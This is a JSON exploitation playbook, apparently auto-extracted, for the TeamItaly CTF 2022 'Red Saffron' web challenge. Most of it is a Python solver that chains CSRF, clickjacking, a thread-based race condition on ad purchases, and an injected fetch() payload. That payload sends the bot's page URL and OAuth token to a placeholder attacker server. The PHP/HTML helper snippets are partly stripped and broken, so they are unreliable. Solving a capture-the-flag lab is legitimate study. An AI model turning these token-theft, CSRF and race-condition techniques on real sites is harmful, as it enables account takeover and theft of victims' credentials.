@@ -1,0 +1,228 @@
+{
+  "id": "teamitaly-teamitalyctf-2022-a713910b3c48",
+  "technique_id": "TECH-69E66B14180CAAD6",
+  "name": "TeamItaly CTF 2022",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "csrf",
+  "platform": "TeamItalyCTF 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "PHP",
+    "Python"
+  ],
+  "description": "Red Saffron is a website where users can store public and private recipes. The target of the attack is the admin, emulated by a bot, and it's private recipe where the flag is stored. It's possible to register two type of users in the webapp, authors and advertisers. An author can create new recipes (public or private) and will get paid if an advertiser buys an ad on its recipe. An advertiser can publish ads on the existing recipes and pay the author.",
+  "concept": "Red Saffron is a website where users can store public and private recipes. The target of the attack is the admin, emulated by a bot, and it's private recipe where the flag is stored. It's possible to register two type of users in the webapp, authors and advertisers. An author can create new recipes (public or private) and will get paid if an advertiser buys an ad on its recipe. An advertiser can publish ads on the existing recipes and pay the author.",
+  "objective": "Reproduce the documented solution for TeamItaly CTF 2022 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2",
+    "Documented command 3",
+    "Documented command 4"
+  ],
+  "flag_method": {
+    "method": "Create a recipe with id that starts with cb Buy the ad of the recipe with a payload to leak the baseURI Redirect the bot login flow to set the redirect_uri to the recipe that starts with cb Leak the token and use it to get the flag",
+    "location": "Get the flag",
+    "format": "2F{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "TeamItaly/TeamItalyCTF-2022",
+    "url": "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/RedSaffron/README.md",
+    "author": "TeamItaly",
+    "license": "not stated",
+    "path": "RedSaffron/README.md",
+    "commit": "56f6d1c2a951132080269782c451692150518d44",
+    "retrieved_at": "2026-11-26T15:56:37.931874+00:00",
+    "content_sha256": "a47fe72c325c5537756fdcdfdb3be55444c82667b85e7533b12aaa8bef9fc618",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "8be8b08166ac9c3ef80437bce56f32885bbc244194eaa42d62f13e98d534bbac",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 3,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/RedSaffron/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/RedSaffron/README.md"
+  ],
+  "source_repository": "TeamItaly/TeamItalyCTF-2022",
+  "author": "TeamItaly",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:56:37.931916+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TeamItaly CTF 2022",
+      "csrf",
+      "TeamItalyCTF 2022"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nimport urllib.parse\nimport random\nimport string\nimport re\nfrom threading import Thread\n\nAUTH_HOST = 'http://uauth.challs.teamitaly.eu'\nBLOG_HOST = 'http://saffron.challs.teamitaly.eu'\nLEAK_URL = 'http://YOUR_SERVER/?leak='\nATTACK_URL = 'http://YOUR_SERVER/start.php'\n\ndef generate_random_string(n=10):\n    return ''.join(random.choices(string.ascii_letters, k=n))\n\ndef generate_random_user(role):\n    return {\n        'username': generate_random_string(),\n        'password': generate_random_string(),\n        'role': role\n    }\n\ndef register(user):\n    r = requests.post(AUTH_HOST + '/register?redirect_uri=' + urllib.parse.quote(BLOG_HOST + '/registered'), data={\n        'username': user['username'],\n        'password': user['password'],\n        'role': user['role']\n    })\n    assert(r.status_code == 200)\n\ndef login(user):\n    r = requests.post(AUTH_HOST + '/auth?redirect_uri=' + urllib.parse.quote(BLOG_HOST + '/cb') + '&response_type=token', data={\n        'username': user['username'],\n        'password': user['password']\n    })\n\n    assert(r.status_code == 200)\n    m = re.search(r'token=<REDACTED_SECRET>', r.url)\n    assert(m)\n    user['token'] = m[1]\n    return m[1]\n\ndef new_post(user, content):\n    r = requests.post(BLOG_HOST + '/new', data={\n        'title': generate_random_string(),\n        'content': content\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    assert(r.status_code == 200)\n    return r.url.split('/')[-1]\n\ndef get_user_balance(user):\n    r = requests.get(BLOG_HOST + '/me', cookies={\n        'token': user['token']\n    })\n    m = re.search(\n        r'Username: (.+)\\s+\\s+Role: (.+)\\s+\\s+Balance: (\\d+)', r.text)\n    assert(m)\n    return int(m[3])\n\ndef ad_is_free(user, recipeid, content):\n    r = requests.post(BLOG_HOST + '/buyad', data={\n        'ad': content,\n        'recipeid': recipeid\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    if('ad already taken' in r.text):\n        return False\n    return True\n\ndef buy_ad_race_condition(user, recipeid, content):\n    r = requests.post(BLOG_HOST + '/buyad', data={\n        'ad': content,\n        'recipeid': recipeid\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    if ('you need to be an advertiser to buy an ad' in r.text\n            or 'not enough money' in r.text):\n        print('.', end='')\n        return\n\n    if('ad already taken' in r.text\n       or 'UNIQUE constraint failed' in r.text):\n        print('V', end='')\n        return\n\n    print('?', end='')\n\nauthor = generate_random_user('author')\nregister(author)\nlogin(author)\n\nadvertiser = generate_random_user('advertiser')\nregister(advertiser)\nlogin(advertiser)\n\npost_payload = f'''\n\n'''\nrecipeid_clickjacking_1 = new_post(author, post_payload)\nrecipeid_get_money = new_post(author, 'ciao')\n\nprint(author)\nprint(advertiser)\n\nwhile(True):\n    print(\n        f'\\n\\nSet the csrf server to buy the ad of post: {recipeid_get_money}')\n    print(\n        f'Make the bot visit the post with recipeid: {recipeid_clickjacking_1}')\n\n    input('\\nEnter to continue...')\n\n    balance = get_user_balance(author)\n\n    print(f'\\nBalance: {balance}\\n')\n\n    if(balance >= 100):\n        break\n\n    print('Retry')\n\nwhile (True):\n    recipeid_attack = new_post(author, 'ciao')\n    if (recipeid_attack[:2] == 'cb'):\n        break\n\npayload_ad = f\"fetch('{LEAK_URL}' + encodeURIComponent(document.baseURI))\"\n\nthreads = []\nfor _ in range(20):\n    t = Thread(target=buy_ad_race_condition,\n               args=(author, recipeid_attack, payload_ad))\n    threads.append(t)\n    t.start()\n\n    t = Thread(target=buy_ad_race_condition, args=(\n        advertiser, recipeid_attack, payload_ad))\n    threads.append(t)\n    t.start()\n\nfor t in threads:\n    t.join()\n\npost_payload = f'''\n\n'''\nrecipeid_clickjacking_2 = new_post(author, post_payload)\n\nprint('\\n\\nExploit post id is: ' + recipeid_attack)\nprint('Make the bot visit the post ' +\n      recipeid_clickjacking_2 + ' to leak the token')",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// index.php\n\nstart exploit\n\nLast leaked data:",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// start.php\n\n    window.open('')\n    document.location = ''",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-4",
+      "phase": "exploitation",
+      "title": "Documented command 4",
+      "action": "Run the documented command 4 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// csrf.php\n\n\" method=\"POST\">\n    \" />\n    \n    Buy\n\n    setTimeout(() => {\n        document.getElementById('submit').click()\n    }, 4000);",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nimport urllib.parse\nimport random\nimport string\nimport re\nfrom threading import Thread\n\nAUTH_HOST = 'http://uauth.challs.teamitaly.eu'\nBLOG_HOST = 'http://saffron.challs.teamitaly.eu'\nLEAK_URL = 'http://YOUR_SERVER/?leak='\nATTACK_URL = 'http://YOUR_SERVER/start.php'\n\ndef generate_random_string(n=10):\n    return ''.join(random.choices(string.ascii_letters, k=n))\n\ndef generate_random_user(role):\n    return {\n        'username': generate_random_string(),\n        'password': generate_random_string(),\n        'role': role\n    }\n\ndef register(user):\n    r = requests.post(AUTH_HOST + '/register?redirect_uri=' + urllib.parse.quote(BLOG_HOST + '/registered'), data={\n        'username': user['username'],\n        'password': user['password'],\n        'role': user['role']\n    })\n    assert(r.status_code == 200)\n\ndef login(user):\n    r = requests.post(AUTH_HOST + '/auth?redirect_uri=' + urllib.parse.quote(BLOG_HOST + '/cb') + '&response_type=token', data={\n        'username': user['username'],\n        'password': user['password']\n    })\n\n    assert(r.status_code == 200)\n    m = re.search(r'token=<REDACTED_SECRET>', r.url)\n    assert(m)\n    user['token'] = m[1]\n    return m[1]\n\ndef new_post(user, content):\n    r = requests.post(BLOG_HOST + '/new', data={\n        'title': generate_random_string(),\n        'content': content\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    assert(r.status_code == 200)\n    return r.url.split('/')[-1]\n\ndef get_user_balance(user):\n    r = requests.get(BLOG_HOST + '/me', cookies={\n        'token': user['token']\n    })\n    m = re.search(\n        r'Username: (.+)\\s+\\s+Role: (.+)\\s+\\s+Balance: (\\d+)', r.text)\n    assert(m)\n    return int(m[3])\n\ndef ad_is_free(user, recipeid, content):\n    r = requests.post(BLOG_HOST + '/buyad', data={\n        'ad': content,\n        'recipeid': recipeid\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    if('ad already taken' in r.text):\n        return False\n    return True\n\ndef buy_ad_race_condition(user, recipeid, content):\n    r = requests.post(BLOG_HOST + '/buyad', data={\n        'ad': content,\n        'recipeid': recipeid\n    },\n        cookies={\n        'token': user['token']\n    })\n\n    if ('you need to be an advertiser to buy an ad' in r.text\n            or 'not enough money' in r.text):\n        print('.', end='')\n        return\n\n    if('ad already taken' in r.text\n       or 'UNIQUE constraint failed' in r.text):\n        print('V', end='')\n        return\n\n    print('?', end='')\n\nauthor = generate_random_user('author')\nregister(author)\nlogin(author)\n\nadvertiser = generate_random_user('advertiser')\nregister(advertiser)\nlogin(advertiser)\n\npost_payload = f'''\n\n'''\nrecipeid_clickjacking_1 = new_post(author, post_payload)\nrecipeid_get_money = new_post(author, 'ciao')\n\nprint(author)\nprint(advertiser)\n\nwhile(True):\n    print(\n        f'\\n\\nSet the csrf server to buy the ad of post: {recipeid_get_money}')\n    print(\n        f'Make the bot visit the post with recipeid: {recipeid_clickjacking_1}')\n\n    input('\\nEnter to continue...')\n\n    balance = get_user_balance(author)\n\n    print(f'\\nBalance: {balance}\\n')\n\n    if(balance >= 100):\n        break\n\n    print('Retry')\n\nwhile (True):\n    recipeid_attack = new_post(author, 'ciao')\n    if (recipeid_attack[:2] == 'cb'):\n        break\n\npayload_ad = f\"fetch('{LEAK_URL}' + encodeURIComponent(document.baseURI))\"\n\nthreads = []\nfor _ in range(20):\n    t = Thread(target=buy_ad_race_condition,\n               args=(author, recipeid_attack, payload_ad))\n    threads.append(t)\n    t.start()\n\n    t = Thread(target=buy_ad_race_condition, args=(\n        advertiser, recipeid_attack, payload_ad))\n    threads.append(t)\n    t.start()\n\nfor t in threads:\n    t.join()\n\npost_payload = f'''\n\n'''\nrecipeid_clickjacking_2 = new_post(author, post_payload)\n\nprint('\\n\\nExploit post id is: ' + recipeid_attack)\nprint('Make the bot visit the post ' +\n      recipeid_clickjacking_2 + ' to leak the token')",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// index.php\n\nstart exploit\n\nLast leaked data:",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// start.php\n\n    window.open('')\n    document.location = ''",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-4",
+      "phase": "exploitation",
+      "title": "Documented command 4",
+      "action": "Run the documented command 4 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// csrf.php\n\n\" method=\"POST\">\n    \" />\n    \n    Buy\n\n    setTimeout(() => {\n        document.getElementById('submit').click()\n    }, 4000);",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:56:38.542395+00:00",
+  "updated_at": "2026-11-26T15:56:38.542413+00:00"
+}
